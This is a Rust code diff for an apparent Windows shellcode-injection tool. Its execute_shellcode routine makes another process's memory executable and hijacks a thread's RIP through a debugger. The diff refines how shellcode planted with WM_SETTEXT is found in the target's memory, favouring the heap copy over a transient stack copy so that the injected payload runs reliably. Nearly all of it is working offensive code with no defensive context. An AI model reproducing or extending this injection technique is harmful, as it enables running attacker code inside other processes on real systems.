@@ -1,5 +1,5 @@
 use crate::cdb::change_thread_rip;
-use crate::thread_enum::{get_main_thread_id, get_wait_thread_id};
+use crate::thread_enum::get_main_thread_id;
 use std::ffi::c_void;
 use widestring::U16CString;
 use windows::Win32::Foundation::{CloseHandle, GetLastError, HANDLE, LPARAM, WPARAM};
@@ -10,10 +10,10 @@ use windows::Win32::System::Memory::{
     PAGE_READWRITE, PAGE_WRITECOPY, VirtualProtectEx, VirtualQueryEx,
 };
 use windows::Win32::System::SystemInformation::{GetNativeSystemInfo, SYSTEM_INFO};
-use windows::Win32::UI::WindowsAndMessaging::{PostThreadMessageW, WM_NULL};
 use windows::Win32::System::Threading::{
     OpenProcess, PROCESS_QUERY_INFORMATION, PROCESS_VM_OPERATION, PROCESS_VM_READ, Sleep,
 };
+use windows::Win32::UI::WindowsAndMessaging::{PostThreadMessageW, WM_NULL};
 
 const CHUNK_SIZE: usize = 1024 * 1024;
 
@@ -109,7 +109,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
         result, shellcode_size, old_protection.0, PAGE_EXECUTE_READWRITE.0
     );
 
-    let Some(main_thread) = get_wait_thread_id(process_id) else {
+    let Some(main_thread) = get_main_thread_id(process_id) else {
         eprintln!("[-] Could not find main thread for PID {process_id}");
         return false;
     };
@@ -130,20 +130,33 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
     true
 }
 
+// WM_SETTEXT can leave the payload in more than one place. Besides the Edit
+// control's real text buffer (a large heap region), the cross-process message
+// marshaling transiently copies it onto the target thread's stack (a tiny,
+// often single-page region). Redirecting RIP into that stack copy makes the
+// thread's own stack grow through and corrupt the code, so it must never beat
+// the real buffer. Collect candidates and prefer the one in the largest
+// (and preferably multipage) region instead of returning the first match.
 fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>) -> usize {
     if pattern.is_empty() {
         return 0;
     }
+
     let mut sys_info: SYSTEM_INFO = SYSTEM_INFO::default();
     unsafe { GetNativeSystemInfo(&mut sys_info) };
 
     let min_addr: usize = sys_info.lpMinimumApplicationAddress as usize;
     let max_addr: usize = sys_info.lpMaximumApplicationAddress as usize;
+    let page_size: usize = sys_info.dwPageSize as usize;
     let pattern_size: usize = pattern.len();
 
     let mut buffer: Vec<u8> = Vec::with_capacity(CHUNK_SIZE + pattern_size);
     let mut address: usize = min_addr;
     let mut mem_info: MEMORY_BASIC_INFORMATION = MEMORY_BASIC_INFORMATION::default();
+
+    let mut best_addr: usize = 0;
+    let mut best_size: usize = 0;
+    let mut best_multipage: bool = false;
 
     while address < max_addr {
         unsafe {
@@ -154,11 +167,13 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
                 size_of::<MEMORY_BASIC_INFORMATION>(),
             ) == 0
             {
-                address += sys_info.dwPageSize as usize;
+                address += page_size;
                 continue;
             }
+
             let region_base: usize = mem_info.BaseAddress as usize;
             let region_end: usize = region_base + mem_info.RegionSize;
+            let region_size: usize = mem_info.RegionSize;
 
             let is_private: bool = mem_info.Type == MEM_PRIVATE;
             let is_committed: bool = mem_info.State == MEM_COMMIT;
@@ -177,8 +192,9 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
                 && is_committed
                 && is_readable
                 && !is_guarded
-                && mem_info.RegionSize >= pattern_size
+                && region_size >= pattern_size
             {
+                let is_multipage: bool = region_size > page_size;
                 let mut carry: usize = 0; // reset for every region
                 let mut chunk_address: usize = region_base;
 
@@ -202,9 +218,21 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
 
                     if let Some(i) = buffer[..total]
                         .windows(pattern_size)
-                        .position(|w: &[u8]| w == pattern.as_slice())
+                        .position(|w| w == pattern.as_slice())
                     {
-                        return chunk_address - carry + i;
+                        let found = chunk_address - carry + i;
+
+                        // A multipage region (the real heap buffer) always beats
+                        // a single-page region (the transient stack copy). Within
+                        // the same class, the largest region wins.
+                        let better = best_addr == 0
+                            || (is_multipage && !best_multipage)
+                            || (is_multipage == best_multipage && region_size > best_size);
+                        if better {
+                            best_addr = found;
+                            best_size = region_size;
+                            best_multipage = is_multipage;
+                        }
                     }
 
                     // Keep the tail so a pattern split across chunks is still found
@@ -215,8 +243,10 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
                     chunk_address += bytes_read;
                 }
             }
+
             address = region_end;
         }
     }
-    0
+
+    best_addr
 }
